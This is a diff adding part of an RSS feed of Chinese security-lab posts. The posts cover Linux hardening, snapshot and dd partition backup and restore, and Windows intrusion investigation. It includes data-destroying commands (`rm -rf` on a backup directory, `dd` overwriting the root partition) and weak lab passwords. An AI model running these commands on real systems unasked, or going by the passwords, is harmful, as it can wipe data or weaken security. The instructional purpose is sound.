+<h4 id="3加强审计日志文件权限">（3）加强审计日志文件权限</h4><p>加固要求：为audit日志文件设置严格的权限，避免日志信息被恶意操作。</p>
+<p>加固方法：</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span><span class="lnt">3
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-gdscript3" data-lang="gdscript3"><span class="line"><span class="cl"><span class="n">chmod</span> <span class="mi">700</span> <span class="o">/</span><span class="k">var</span><span class="o">/</span><span class="nb">log</span><span class="o">/</span><span class="n">audit</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="n">chmod</span> <span class="mi">600</span> <span class="o">/</span><span class="k">var</span><span class="o">/</span><span class="nb">log</span><span class="o">/</span><span class="n">audit</span><span class="o">/</span><span class="n">audit</span><span class="o">.</span><span class="n">log</span>
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-9ddabf884cbd.webp">
+    <img src="/images/emergency/em-9ddabf884cbd.webp"
+         alt="Linux 系统安全加固实验：（3）加强审计日志文件权限 配图 33"
+         
+         loading="lazy" decoding="async" width="1192" height="223"/>
+</a></p>
+<p>查看日志文件权限和日志目录权限</p>
+<h3 id="6防物理攻击">6.防物理攻击</h3><p>bootloader安全配置</p>
+<p>加固要求：要求用户在系统引导程序执行之前输入boot口令，避免非授权用户改变启动参数或者改变引导分区，从而降低系统安全性被削弱的风险（如在启动时关闭selinux、进入单用户模式等）。</p>
+<p>加固方法：grub2-setpassword</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-725cd470d291.webp">
+    <img src="/images/emergency/em-725cd470d291.webp"
+         alt="Linux 系统安全加固实验：6.防物理攻击 配图 34"
+         
+         loading="lazy" decoding="async" width="763" height="129"/>
+</a></p>
+<p>重启服务器</p>
+]]></content:encoded>
+    </item>
+    <item>
+      <title>Linux 系统备份和恢复</title>
+      <link>https://yuexuan521.github.io/zh/posts/linux%E7%B3%BB%E7%BB%9F%E5%A4%87%E4%BB%BD%E5%92%8C%E6%81%A2%E5%A4%8D/</link>
+      <pubDate>Sat, 17 Jan 2026 09:00:00 +0800</pubDate>
+      <guid>https://yuexuan521.github.io/zh/posts/linux%E7%B3%BB%E7%BB%9F%E5%A4%87%E4%BB%BD%E5%92%8C%E6%81%A2%E5%A4%8D/</guid>
+      <description>掌握 Linux 下文件系统快照、分区镜像与数据恢复的常用方法，并完成备份与还原实验。</description>
+      <content:encoded><![CDATA[<h2 id="知识点">知识点</h2><blockquote>
+<p>知识点1：文件系统快照</p>
+<ul>
+<li>对于文件系统来说，快照是文件系统的一个即时拷贝，它包含了文件系统在快照生成时刻所有的信息，而且本身也是一个完整可用的副本。</li>
+</ul>
+<p>知识点2：分区镜像</p>
+<ul>
+<li>分区镜像是对磁盘分区进行bit级别的拷贝，它包含了分区中的一切信息，包括元数据，如文件系统、分区表等。</li>
+</ul>
+</blockquote>
+<p><strong>本实验中，快照与镜像的区别在：快照复制的是文件，而镜像则复制分区的每一个bit。</strong></p>
+<hr>
+<h2 id="实验步骤">实验步骤</h2><h3 id="1使用backintime创建和恢复系统快照">1.使用backintime创建和恢复系统快照</h3><h4 id="1配置backintime">（1）配置backintime</h4><p>打开终端，依次输入<code>su - root</code>命令→输入root口令：toor，切换到root身份。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-33bcf1da0597.webp">
+    <img src="/images/emergency/em-33bcf1da0597.webp"
+         alt="Linux 系统备份和恢复：（1）配置backintime 配图 1"
+         
+         loading="eager" decoding="async" fetchpriority="high" width="681" height="96"/>
+</a></p>
+<p>输入命令：<code>backintime-qt</code>启动backintime图形程序。</p>
+<blockquote>
+<p><code>backintime-qt</code> 是 Back In Time 备份软件的图形界面版本。</p>
+</blockquote>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-84b5800d32aa.webp">
+    <img src="/images/emergency/em-84b5800d32aa.webp"
+         alt="Linux 系统备份和恢复：（1）配置backintime 配图 2"
+         
+         loading="lazy" decoding="async" width="1440" height="388"/>
+</a></p>
+<p>选择No，启动backintime图形程序</p>
+<p>在General标签页，选择将快照文件以加密方式保存到本地的/data目录，并设置相应的密码。（密码123456789）</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-92a8224b2ec1.webp">
+    <img src="/images/emergency/em-92a8224b2ec1.webp"
+         alt="Linux 系统备份和恢复：（1）配置backintime 配图 3"
+         
+         loading="lazy" decoding="async" width="1095" height="961"/>
+</a></p>
+<p>在Include标签页，单击【Addfolder】按钮，选择根目录。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-316dafc6bc72.webp">
+    <img src="/images/emergency/em-316dafc6bc72.webp"
+         alt="Linux 系统备份和恢复：（1）配置backintime 配图 4"
+         
+         loading="lazy" decoding="async" width="1108" height="963"/>
+</a></p>
+<p>在Exclude标签页，选择排除在快照之外的文件类型，这里保持默认。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-8c6916b6fe09.webp">
+    <img src="/images/emergency/em-8c6916b6fe09.webp"
+         alt="Linux 系统备份和恢复：（1）配置backintime 配图 5"
+         
+         loading="lazy" decoding="async" width="1101" height="961"/>
+</a></p>
+<p>其它标签页的配置也保持默认，单击【OK】按钮，保存配置更改。系统提示创建一个新的加密目录，单击【Yes】按钮。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-5aee8699a115.webp">
+    <img src="/images/emergency/em-5aee8699a115.webp"
+         alt="Linux 系统备份和恢复：（1）配置backintime 配图 6"
+         
+         loading="lazy" decoding="async" width="1108" height="961"/>
+</a></p>
+<p>输入密码，单击【OK】按钮，结束配置。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-4d74eac6403d.webp">
+    <img src="/images/emergency/em-4d74eac6403d.webp"
+         alt="Linux 系统备份和恢复：（1）配置backintime 配图 7"
+         
+         loading="lazy" decoding="async" width="1096" height="952"/>
+</a></p>
+<h4 id="2使用backintime创建快照">（2）使用backintime创建快照</h4><p>在BackInTime主窗口，单击最左边的拍摄快照按钮。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-9d5aa138a254.webp">
+    <img src="/images/emergency/em-9d5aa138a254.webp"
+         alt="Linux 系统备份和恢复：（2）使用backintime创建快照 配图 8"
+         
+         loading="lazy" decoding="async" width="1386" height="911"/>
+</a></p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-0c75a4b4dd45.webp">
+    <img src="/images/emergency/em-0c75a4b4dd45.webp"
+         alt="Linux 系统备份和恢复：（2）使用backintime创建快照 配图 9"
+         
+         loading="lazy" decoding="async" width="1390" height="931"/>
+</a></p>
+<p>等待快照拍摄完成，查看快照，并关闭backintine软件。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-369a3d8cd1d7.webp">
+    <img src="/images/emergency/em-369a3d8cd1d7.webp"
+         alt="Linux 系统备份和恢复：（2）使用backintime创建快照 配图 10"
+         
+         loading="lazy" decoding="async" width="1388" height="913"/>
+</a></p>
+<p>在/data目录下，可以看到快照的名称被加密了。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-ab46a2d1589a.webp">
+    <img src="/images/emergency/em-ab46a2d1589a.webp"
+         alt="Linux 系统备份和恢复：（2）使用backintime创建快照 配图 11"
+         
+         loading="lazy" decoding="async" width="731" height="127"/>
+</a></p>
+<p>对备份文件进行打包、压缩，并计算散列值**（注：以下命令须在根目录下执行）**。</p>
+<p>根目录输入命令：<code>tar -czvf /data/backup.tar.gz /data/快照文件名</code>对备份文件打包并压缩。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">tar -czvf /data/backup.tar.gz /data/z-ZTq...
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-465bf3325ba5.webp">
+    <img src="/images/emergency/em-465bf3325ba5.webp"
+         alt="Linux 系统备份和恢复：（2）使用backintime创建快照 配图 12"
+         
+         loading="lazy" decoding="async" width="1180" height="37"/>
+</a></p>
+<p>根目录输入命令：<code>md5sum /data/backup.tar.gz &gt; /data/backup.md5</code>将生成文件的md5保存到文件。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">md5sum /data/backup.tar.gz &gt; /data/backup.md5
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-23554e3b5b12.webp">
+    <img src="/images/emergency/em-23554e3b5b12.webp"
+         alt="Linux 系统备份和恢复：（2）使用backintime创建快照 配图 13"
+         
+         loading="lazy" decoding="async" width="925" height="31"/>
+</a></p>
+<p>根目录输入命令：<code>rm -rf /data/快照文件名</code>删除备份目录。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">rm -rf /data/z-ZTq...
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-8de43570ce4c.webp">
+    <img src="/images/emergency/em-8de43570ce4c.webp"
+         alt="Linux 系统备份和恢复：（2）使用backintime创建快照 配图 14"
+         
+         loading="lazy" decoding="async" width="825" height="37"/>
+</a></p>
+<p><strong>根目录</strong>输入命令：<code>tar xzf /data/backup.tar.gz</code>。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">tar xzf /data/backup.tar.gz
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-075cfeaffbdc.webp">
+    <img src="/images/emergency/em-075cfeaffbdc.webp"
+         alt="Linux 系统备份和恢复：（2）使用backintime创建快照 配图 15"
+         
+         loading="lazy" decoding="async" width="742" height="37"/>
+</a></p>
+<h4 id="3使用backintime恢复快照">（3）使用backintime恢复快照</h4><p>为了验证快照的恢复效果，在恢复快照前输入命令：<code>apt remove net-tools</code>删除net-tools软件。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-gdscript3" data-lang="gdscript3"><span class="line"><span class="cl"><span class="n">apt</span> <span class="n">remove</span> <span class="n">net</span><span class="o">-</span><span class="n">tools</span>
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-0c3e42a2150c.webp">
+    <img src="/images/emergency/em-0c3e42a2150c.webp"
+         alt="Linux 系统备份和恢复：（3）使用backintime恢复快照 配图 16"
+         
+         loading="lazy" decoding="async" width="1141" height="430"/>
+</a></p>
+<p>net-tools软件删除后，将无法使用ifconfig命令。（<code>dpkg -l | grep net-tools</code> 这个命令组合在 Linux 系统中用于查找是否安装了 <code>net-tools</code> 软件包。）</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-970e0ff233e5.webp">
+    <img src="/images/emergency/em-970e0ff233e5.webp"
+         alt="Linux 系统备份和恢复：（3）使用backintime恢复快照 配图 17"
+         
+         loading="lazy" decoding="async" width="1261" height="90"/>
+</a></p>
+<p>输入命令：<code>md5sum -c /data/backup.md5</code>通过md5值验证文件的完整性。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">md5sum -c /data/backup.md5
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-8e7b5a03324b.webp">
+    <img src="/images/emergency/em-8e7b5a03324b.webp"
+         alt="Linux 系统备份和恢复：（3）使用backintime恢复快照 配图 18"
+         
+         loading="lazy" decoding="async" width="717" height="82"/>
+</a></p>
+<p>依次输入命令：<code>su – root</code>、<code>backintime-qt</code>运行backintime。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-bd080202fe19.webp">
+    <img src="/images/emergency/em-bd080202fe19.webp"
+         alt="Linux 系统备份和恢复：（3）使用backintime恢复快照 配图 19"
+         
+         loading="lazy" decoding="async" width="1411" height="268"/>
+</a></p>
+<p>依次选择【Restore】→【Restore】，弹出确认窗口，单击【Yes】按钮。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-7ad75a6de79a.webp">
+    <img src="/images/emergency/em-7ad75a6de79a.webp"
+         alt="Linux 系统备份和恢复：（3）使用backintime恢复快照 配图 20"
+         
+         loading="lazy" decoding="async" width="1392" height="636"/>
+</a></p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-3f49dd16d925.webp">
+    <img src="/images/emergency/em-3f49dd16d925.webp"
+         alt="Linux 系统备份和恢复：（3）使用backintime恢复快照 配图 21"
+         
+         loading="lazy" decoding="async" width="591" height="742"/>
+</a></p>
+<p>开始恢复快照，backintime将显示恢复的过程。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-91207f8d3c2d.webp">
+    <img src="/images/emergency/em-91207f8d3c2d.webp"
+         alt="Linux 系统备份和恢复：（3）使用backintime恢复快照 配图 22"
+         
+         loading="lazy" decoding="async" width="1030" height="871"/>
+</a></p>
+<p>单击Close按钮，关闭Restore窗口，之后关闭backintime主窗口。</p>
+<p>在不重启计算机的情况下快照即可被恢复。查看net-tools软件的安装情况。ifconfig命令也可以使用了，说明快照恢复成功。</p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-2d028c9c9680.webp">
+    <img src="/images/emergency/em-2d028c9c9680.webp"
+         alt="Linux 系统备份和恢复：（3）使用backintime恢复快照 配图 23"
+         
+         loading="lazy" decoding="async" width="1440" height="79"/>
+</a></p>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-296bcc14fafd.webp">
+    <img src="/images/emergency/em-296bcc14fafd.webp"
+         alt="Linux 系统备份和恢复：（3）使用backintime恢复快照 配图 24"
+         
+         loading="lazy" decoding="async" width="1065" height="496"/>
+</a></p>
+<hr>
+<h3 id="2使用dd创建和恢复分区镜像">2.使用dd创建和恢复分区镜像</h3><h4 id="1查看分区情况">（1）查看分区情况</h4><p>输入命令：<code>fdisk -l</code>查看文件系统。当前系统中存在一块硬盘，上面有三个分区：/dev/sda1和/dev/sda3都是Linux分区，/dev/sda5是交换分区。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">fdisk -l
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-283f61b26b09.webp">
+    <img src="/images/emergency/em-283f61b26b09.webp"
+         alt="Linux 系统备份和恢复：（1）查看分区情况 配图 25"
+         
+         loading="lazy" decoding="async" width="1206" height="381"/>
+</a></p>
+<p>输入命令：<code>mount | grepsda</code>查看分区的挂载情况。/dev/sda1挂载为根文件系统，/dev/sda3挂载到/data目录。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">mount | grepsda
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-680851d735fc.webp">
+    <img src="/images/emergency/em-680851d735fc.webp"
+         alt="Linux 系统备份和恢复：（1）查看分区情况 配图 26"
+         
+         loading="lazy" decoding="async" width="1101" height="103"/>
+</a></p>
+<h4 id="2使用dd创建根分区的镜像文件">（2）使用dd创建根分区的镜像文件</h4><p>输入命令：<code>dd if=/dev/sda1 of=/data/sda1.img conv=noerror,sync</code>开始创建镜像文件。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">dd if=/dev/sda1 of=/data/sda1.img conv=noerror,sync
+</span></span></code></pre></td></tr></table>
+</div>
+</div><blockquote>
+<p><code>dd</code> 是一个在类Unix系统中广泛使用的命令行工具，用于转换和复制数据。<code>dd</code> 命令的全称是 &ldquo;data duplicator&rdquo;，它可以逐位地复制文件或设备的内容，并支持多种转换操作。</p>
+<p>指令 <code>dd if=/dev/sda1 of=/data/sda1.img conv=noerror,sync</code> 具体分解如下：</p>
+<ul>
+<li>
+<p><strong>if=/dev/sda1</strong>：</p>
+<ul>
+<li><code>if</code> 参数代表“输入文件”（input file），在这个例子中指定的是 <code>/dev/sda1</code>，这是一个指向硬盘第一个主分区的设备文件。这意味着命令将从这个分区读取数据。</li>
+</ul>
+</li>
+<li>
+<p><strong>of=/data/sda1.img</strong>：</p>
+<ul>
+<li><code>of</code> 参数代表“输出文件”（output file），指定的是 <code>/data/sda1.img</code>。这意味着从 <code>/dev/sda1</code> 读取的数据将被复制并保存到名为 <code>sda1.img</code> 的文件中，这个文件会位于 <code>/data/</code> 目录下。最终得到的是一个包含了 <code>/dev/sda1</code> 分区完整内容的镜像文件。</li>
+</ul>
+</li>
+<li>
+<p><strong>conv=noerror,sync</strong>：</p>
+<ul>
+<li><code>conv</code> 参数指定了在复制过程中应使用的转换选项：
+<ul>
+<li><code>noerror</code>：即使在读取源设备（这里是 <code>/dev/sda1</code>）的过程中遇到错误（例如读取到坏块），<code>dd</code> 也会尝试继续复制其他部分，而不会立即停止。这有助于在制作磁盘镜像时即便存在一些读取错误也能尽可能多地保存有效数据。</li>
+<li><code>sync</code>：确保所有输入块都被完全填充（如果需要的话，用0填充），并在写入输出之前刷新缓存。这意味着在创建镜像文件时，它会确保每个输出块都是完整的，且所有数据都会同步到磁盘上，减少数据丢失的风险。</li>
+</ul>
+</li>
+</ul>
+</li>
+</ul>
+<p>总结来说，这条命令的作用是创建 <code>/dev/sda1</code> 分区的原始磁盘映像文件 <code>/data/sda1.img</code>，在复制过程中，即使遇到读错误也会继续，并确保所有数据同步写入目标文件。这个操作通常用于备份分区数据、制作可启动盘镜像或进行数据恢复工作等场景。</p>
+</blockquote>
+<p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-21264f641377.webp">
+    <img src="/images/emergency/em-21264f641377.webp"
+         alt="Linux 系统备份和恢复：（2）使用dd创建根分区的镜像文件 配图 27"
+         
+         loading="lazy" decoding="async" width="988" height="120"/>
+</a></p>
+<p>打开一个新终端，输入命令：<code>watch -n 5 pkill -USR1 ^dd$</code>查看dd执行的进度。</p>
+<p>依次输入命令：<code>cd /data</code>、<code>ls -lh</code>查看镜像文件信息。如下图所示，生成了一个与/dev/sda2分区大小相同的文件。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span><span class="lnt">3
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">cd /data
+</span></span><span class="line"><span class="cl">ls -lh
+</span></span><span class="line"><span class="cl">ls -lh /data/
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-c2bb448d7393.webp">
+    <img src="/images/emergency/em-c2bb448d7393.webp"
+         alt="Linux 系统备份和恢复：（2）使用dd创建根分区的镜像文件 配图 28"
+         
+         loading="lazy" decoding="async" width="1086" height="244"/>
+</a></p>
+<p>输入命令：<code>md5sum /data/sda1.img &gt; /data/sda1.md5</code>生成镜像文件的hash值。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">md5sum /data/sda1.img &gt; /data/sda1.md5
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-19942b1be5cc.webp">
+    <img src="/images/emergency/em-19942b1be5cc.webp"
+         alt="Linux 系统备份和恢复：（2）使用dd创建根分区的镜像文件 配图 29"
+         
+         loading="lazy" decoding="async" width="811" height="34"/>
+</a></p>
+<h4 id="3使用dd通过镜像文件恢复根分区">（3）使用dd通过镜像文件恢复根分区</h4><p>输入命令：<code>apt remove net-tools</code>删除net-tools软件。</p>
+<p>输入命令：<code>md5sum -c /data/sda1.md5</code>验证镜像文件的完整性。</p>
+<p>输入命令：<code>dd if=/data/sda1.img of=/dev/sda1 conv=noerror,sync</code>开始恢复。（恢复过程时间较长，请耐心等待）</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span><span class="lnt">3
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-gdscript3" data-lang="gdscript3"><span class="line"><span class="cl"><span class="n">apt</span> <span class="n">remove</span> <span class="n">net</span><span class="o">-</span><span class="n">tools</span>
+</span></span><span class="line"><span class="cl"><span class="n">md5sum</span> <span class="o">-</span><span class="n">c</span> <span class="o">/</span><span class="n">data</span><span class="o">/</span><span class="n">sda1</span><span class="o">.</span><span class="n">md5</span>
+</span></span><span class="line"><span class="cl"><span class="n">dd</span> <span class="k">if</span><span class="o">=/</span><span class="n">data</span><span class="o">/</span><span class="n">sda1</span><span class="o">.</span><span class="n">img</span> <span class="n">of</span><span class="o">=/</span><span class="n">dev</span><span class="o">/</span><span class="n">sda1</span> <span class="n">conv</span><span class="o">=</span><span class="n">noerror</span><span class="p">,</span><span class="n">sync</span>
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-14f40250d3be.webp">
+    <img src="/images/emergency/em-14f40250d3be.webp"
+         alt="Linux 系统备份和恢复：（3）使用dd通过镜像文件恢复根分区 配图 30"
+         
+         loading="lazy" decoding="async" width="1153" height="598"/>
+</a></p>
+<p>在dd操作完成后输入命令：<code>reboot</code>重启系统。</p>
+<p>进入系统后，输入命令：<code>dpkg -l|grep net-tools</code>查看net-tools软件。可以看到安装了net-tools，<code>ifconfig</code>命令也成功执行，说明系统通过dd恢复成功。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-gdscript3" data-lang="gdscript3"><span class="line"><span class="cl"><span class="n">dpkg</span> <span class="o">-</span><span class="n">l</span><span class="o">|</span><span class="n">grep</span> <span class="n">net</span><span class="o">-</span><span class="n">tools</span>
+</span></span><span class="line"><span class="cl"><span class="n">ifconfig</span>
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><a class="post-img-view" data-fancybox="gallery" href="/images/emergency/em-7b697f305bfd.webp">
+    <img src="/images/emergency/em-7b697f305bfd.webp"
+         alt="Linux 系统备份和恢复：（3）使用dd通过镜像文件恢复根分区 配图 31"
+         
+         loading="lazy" decoding="async" width="1440" height="591"/>
+</a></p>
+]]></content:encoded>
+    </item>
+    <item>
+      <title>第一章：入侵排查篇</title>
+      <link>https://yuexuan521.github.io/zh/posts/%E7%AC%AC%E4%B8%80%E7%AB%A0%E5%85%A5%E4%BE%B5%E6%8E%92%E6%9F%A5%E7%AF%87/</link>
+      <pubDate>Mon, 05 Jan 2026 09:00:00 +0800</pubDate>
+      <guid>https://yuexuan521.github.io/zh/posts/%E7%AC%AC%E4%B8%80%E7%AB%A0%E5%85%A5%E4%BE%B5%E6%8E%92%E6%9F%A5%E7%AF%87/</guid>
+      <description>从账号、进程、网络连接与日志入手，梳理 Windows / Linux 主机被入侵后的排查思路与处置步骤。</description>
+      <content:encoded><![CDATA[<blockquote>
+<p>注：本文部分配图在原始文档或实验环境中已不可用，仅保留可用的本地配图与文字。</p>
+</blockquote>
+<h2 id="第1篇window入侵排查">第1篇：window入侵排查</h2><h3 id="0x00-前言">0x00 前言</h3><p>当企业发生黑客入侵、系统崩溃或其它影响业务正常运行的安全事件时，急需第一时间进行处理，使企业的网络信息系统在最短时间内恢复正常工作，进一步查找入侵来源，还原入侵事故过程，同时给出解决方案与防范措施，为企业挽回或减少经济损失。</p>
+<p>常见的应急响应事件分类：</p>
+<p>web入侵：网页挂马、主页篡改、Webshell</p>
+<p>系统入侵：病毒木马、勒索软件、远控后门</p>
+<p>网络攻击：DDOS攻击、DNS劫持、ARP欺骗</p>
+<p>针对常见的攻击事件，结合工作中应急响应事件分析和解决的方法，总结了一些Window服务器入侵排查的思路。</p>
+<h3 id="0x01-入侵排查思路">0x01 入侵排查思路</h3><h4 id="11-检查系统账号安全">1.1 检查系统账号安全</h4><p>1、查看服务器是否有弱口令，远程管理端口是否对公网开放。检查方法：据实际情况咨询相关服务器管理员。</p>
+<p>2、查看服务器是否存在可疑账号、新增账号。</p>
+<p>检查方法：打开 cmd 窗口，输入 <code>lusrmgr.msc</code> 命令，查看是否有新增/可疑的账号（该命令不适用于Windows 11)，如有管理员群组的</p>
+<p>（Administrators）里的新增账户，如有，请立即禁用或删除掉。</p>
+<p>3、查看服务器是否存在隐藏账号、克隆账号。检查方法：</p>
+<p>a、打开注册表 ，查看管理员对应键值。</p>
+<table>
+  <thead>
+      <tr>
+          <th></th>
+          <th></th>
+      </tr>
+  </thead>
+  <tbody>
+      <tr>
+          <td></td>
+          <td></td>
+      </tr>
+  </tbody>
+</table>
+<p>b、使用D盾_web查杀工具，集成了对克隆账号检测的功能。</p>
+<p>4、结合日志，查看管理员登录时间、用户名是否存在异常。检查方法：</p>
+<p>a、Win+R打开运行，输入“eventvwr.msc”，回车运行，打开“事件查看器”。</p>
+<p>b、导出Windows日志&ndash;安全，利用Log Parser进行分析。</p>
+<h4 id="12-检查异常端口进程">1.2 检查异常端口、进程</h4><p>1、检查端口连接情况，是否有远程连接、可疑连接。检查方法：</p>
+<p>a、netstat -ano 查看目前的网络连接，定位可疑的ESTABLISHED</p>
+<table>
+  <thead>
+      <tr>
+          <th></th>
+          <th></th>
+      </tr>
+  </thead>
+  <tbody>
+      <tr>
+          <td></td>
+          <td></td>
+      </tr>
+  </tbody>
+</table>
+<p>b、根据netstat 定位出的pid，再通过tasklist命令进行进程定位 tasklist | ﬁndstr “PID”</p>
+<p>2、进程</p>
+<p>检查方法：</p>
+<p>a、开始&ndash;运行&ndash;输入msinfo32，依次点击“软件环境→正在运行任务”就可以查看到进程的详细信息，比如进程路径、进程ID、文件创建日期、启动时间等。</p>
+<p>b、打开D盾_web查杀工具，进程查看，关注没有签名信息的进程。</p>
+<p>c、通过微软官方提供的 Process Explorer 等工具进行排查 。</p>
+<p>d、查看可疑的进程及其子进程。可以通过观察以下内容：</p>
+<table>
+  <thead>
+      <tr>
+          <th></th>
+          <th></th>
+      </tr>
+  </thead>
+  <tbody>
+      <tr>
+          <td></td>
+          <td></td>
+      </tr>
+  </tbody>
+</table>
+<p>3、小技巧：</p>
+<p>a、查看端口对应的PID： netstat -ano | ﬁndstr “port”</p>
+<p>b、查看进程对应的PID：任务管理器&ndash;查看&ndash;选择列&ndash;PID 或者 tasklist | ﬁndstr “PID”</p>
+<p>c、查看进程对应的程序位置：</p>
+<p>任务管理器&ndash;选择对应进程&ndash;右键打开文件位置运行输入 wmic，cmd界面 输入 process</p>
+<p>d、tasklist /svc 进程&ndash;PID&ndash;服务</p>
+<p>e、查看Windows服务所对应的端口： %system%/system32/drivers/etc/services（一般%system%就是C:\Windows）</p>
+<h4 id="13-检查启动项计划任务服务">1.3 检查启动项、计划任务、服务</h4><p>1、检查服务器是否有异常的启动项。检查方法：</p>
+<p>a、登录服务器，单击【开始】&gt;【所有程序】&gt;【启动】，默认情况下此目录在是一个空目录，确认是否有非业务</p>
